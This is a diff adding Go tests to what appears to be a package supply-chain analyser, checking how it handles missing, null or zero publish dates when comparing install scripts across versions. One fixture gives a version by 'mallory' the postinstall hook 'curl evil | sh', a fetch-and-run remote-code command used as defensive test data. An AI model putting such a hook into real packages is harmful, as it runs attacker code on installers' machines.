@@ -860,3 +860,45 @@ func TestPathOfKeepsAtMost8Names(t *testing.T) {
 		t.Errorf("9 names from the direct dependency: %v, %q; want no path past 8 names", direct, path)
 	}
 }
+
+// withDate replaces the date pack gives version with raw, or drops it
+// when raw is empty.
+func withDate(pack, version, raw string) string {
+	var doc, times map[string]json.RawMessage
+	_ = json.Unmarshal([]byte(pack), &doc)
+	_ = json.Unmarshal(doc["time"], &times)
+	if raw == "" {
+		delete(times, version)
+	} else {
+		times[version] = json.RawMessage(raw)
+	}
+	doc["time"] = must(json.Marshal(times))
+	return string(must(json.Marshal(doc)))
+}
+
+func TestReadSignalsStopsTheAnalysisWhenTheDocumentDoesNotDateTheEnteringVersion(t *testing.T) {
+	b := old("2.0.0", "mallory")
+	b.scripts = map[string]string{"postinstall": "curl evil | sh"}
+	pack := signalPackument("quiet", old("1.0.0", "alice"), b, old("3.0.0", "alice"))
+	for _, c := range []struct{ name, raw string }{{"no date", ""}, {"a null date", "null"}, {"a zero date", `"0001-01-01T00:00:00Z"`}} {
+		t.Run(c.name, func(t *testing.T) {
+			r, project := signalRun(newSignalRegistry(t, withDate(pack, "2.0.0", c.raw)), noOSV(t), "quiet@1.0.0")
+			err := r.stepReadSignals(project, tree("quiet@2.0.0"))
+			if err == nil || !strings.Contains(err.Error(), "quiet") || !strings.Contains(err.Error(), "2.0.0") || r.result.SignalsChecked != nil {
+				t.Fatalf("err = %v, signals %+v, checked %+v; want the step stopped naming quiet 2.0.0, nothing checked", err, r.result.Signals, r.result.SignalsChecked)
+			}
+		})
+	}
+}
+
+func TestReadSignalsTakesTheHeldVersionAsTheVersionBeforeWithoutItsDate(t *testing.T) {
+	script := map[string]string{"postinstall": "node setup.js"}
+	pack := signalPackument("pkg", old("1.0.0", "alice"),
+		ver{v: "1.5.0", at: "2020-01-05T00:00:00Z", by: "alice", scripts: script},
+		ver{v: "2.0.0", at: "2020-01-06T00:00:00Z", by: "alice", scripts: script})
+	r, project := signalRun(newSignalRegistry(t, withDate(pack, "1.0.0", "")), noOSV(t), "pkg@1.0.0")
+	s := signalOf(readOne(t, r, project, []string{"pkg@2.0.0"}, "pkg"), InstallScript)
+	if s == nil || s.Facts.Previous != "1.0.0" {
+		t.Errorf("signal = %+v, want the postinstall compared with 1.0.0, held though the registry does not date it", s)
+	}
+}
